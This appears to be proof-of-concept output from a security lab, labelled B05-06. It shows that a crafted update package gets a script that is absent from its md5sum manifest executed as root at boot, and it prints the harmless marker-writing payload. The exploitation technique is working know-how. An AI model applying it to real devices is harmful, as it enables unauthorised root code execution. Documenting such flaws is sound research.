@@ -1,0 +1,46 @@
+root partition /dev/sda2: first 174972928 bytes compared
+  rootfs.sfs inside the crafted package : sha256 652a11b0d5108661f1f2d261bbe50eb12afa2a74138677484258f710d4884680
+  image written by the stock /init       : sha256 652a11b0d5108661f1f2d261bbe50eb12afa2a74138677484258f710d4884680
+  root partition matches package rootfs : True
+
+boot partition /dev/sda1 after both boots (debugfs ls -l /):
+        2   40755 (2)      0      0    4096 29-Dec-2026 04:40 ..
+       11   40700 (2)      0      0   16384 29-Dec-2026 04:39 lost+found
+       29  100644 (1)      0      0     496 10-Nov-2026 17:49 VERSIONS
+       14  100644 (1)   1000    100    3169 29-Dec-2026 04:36 b05-06-lab.sh
+       16  100644 (1)   1000    100     622 29-Dec-2026 04:37 boot.cfg
+       28  100664 (1)      0      0   1152015 10-Nov-2026 17:49 bootlogo.ppm
+       27  100664 (1)      0      0     218 10-Nov-2026 17:49 grub.cfg
+       26  100664 (1)      0      0   8671744 10-Nov-2026 17:49 linux
+       25  100664 (1)      0      0     264 10-Nov-2026 17:49 md5sum
+       21  100644 (1)      0      0    3109 29-Dec-2026 04:40 default.cf
+       23  100777 (1)      0      0      42 10-Nov-2026 16:05 up2date.pre
+       13  100755 (1)      0      0     629 10-Nov-2026 16:05 up2date.post
+       12  100644 (1)      0      0      62 29-Dec-2026 04:40 b05-06-poc-post-ran.txt
+  
+
+--- b05-06-poc-post-ran.txt ---
+  up2date.post ran as 0 (uid) at 20.27s uptime, kernel 4.19.325
+  debugfs 1.47.2 (1-Jan-2025)
+
+--- up2date.post ---
+  #!/bin/sh
+  # B05-06 proof-of-concept payload. This file is NOT listed in the package's md5sum manifest.
+  # /etc/scripts/unlocked/up2date line 224 sources it as root after the files were moved to /boot.
+  echo "B05-06-POC up2date.post: running as $(id) on $(cat /proc/sys/kernel/hostname), uptime $(cut -d' ' -f1 /proc/uptime)s"
+  mount -o remount,rw /boot
+  echo "up2date.post ran as $(id -u) (uid) at $(cut -d' ' -f1 /proc/uptime)s uptime, kernel $(uname -r)" > /boot/b05-06-poc-post-ran.txt
+  mount -o remount,ro /boot
+  echo "B05-06-POC up2date.post: marker written to /boot/b05-06-poc-post-ran.txt: $(cat /boot/b05-06-poc-post-ran.txt)"
+  debugfs 1.47.2 (1-Jan-2025)
+
+--- md5sum ---
+  b448fdf820e8f7f6e9b8dd6ea248f9bd  VERSIONS
+  cafcfd40ea0aa6e33bb4a1317a69bfa6  bootlogo.ppm
+  acfffa75ce6cc95a043bf61a7797846f  grub.cfg
+  180dced6e8c7b81f317a631bc5e92436  linux
+  733697d7a3acf0eaf779e6244201d964  rootfs.sfs
+  c9fc2fe309e6c2744b64d3237832fb22  up2date.pre
+  debugfs 1.47.2 (1-Jan-2025)
+
+bootlogo.ppm staged in /boot by up2date: size 1152015 md5 cafcfd40ea0aa6e33bb4a1317a69bfa6
